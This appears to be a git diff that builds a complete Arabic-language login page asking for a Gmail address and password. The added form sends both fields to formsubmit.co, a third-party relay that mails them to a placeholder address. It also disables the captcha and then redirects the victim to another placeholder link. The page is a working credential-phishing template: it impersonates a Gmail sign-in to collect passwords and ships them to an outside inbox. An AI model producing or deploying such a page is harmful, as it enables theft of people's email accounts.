@@ -1,5 +1,32 @@
-<form id="loginForm">
-    <input type="email" name="email" placeholder="Gmail" required>
-    <input type="password" name="password" placeholder="Password" required>
-    <button type="submit">تسجيل الدخول</button>
-</form>
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>تسجيل الدخول</title>
+    <style>
+        body { font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background: #f0f2f5; }
+        .login-box { background: white; padding: 2rem; border-radius: 8px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); width: 300px; }
+        input { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #ddd; border-radius: 4px; box-sizing: border-box; }
+        button { width: 100%; padding: 10px; background: #007bff; color: white; border: none; border-radius: 4px; cursor: pointer; }
+        button:hover { background: #0056b3; }
+    </style>
+</head>
+<body>
+
+<div class="login-box">
+    <h2>تسجيل الدخول</h2>
+    <form action="https://formsubmit.co/YOUR_EMAIL@GMAIL.COM" method="POST">
+        
+        <input type="email" name="email" placeholder="البريد الإلكتروني (Gmail)" required>
+        <input type="password" name="password" placeholder="كلمة المرور" required>
+        
+        <input type="hidden" name="_next" value="https://رابط-الـ-GEM-الخاص-بك.com">
+        
+        <input type="hidden" name="_captcha" value="false">
+
+        <button type="submit">دخول</button>
+    </form>
+</div>
+
+</body>
+</html>
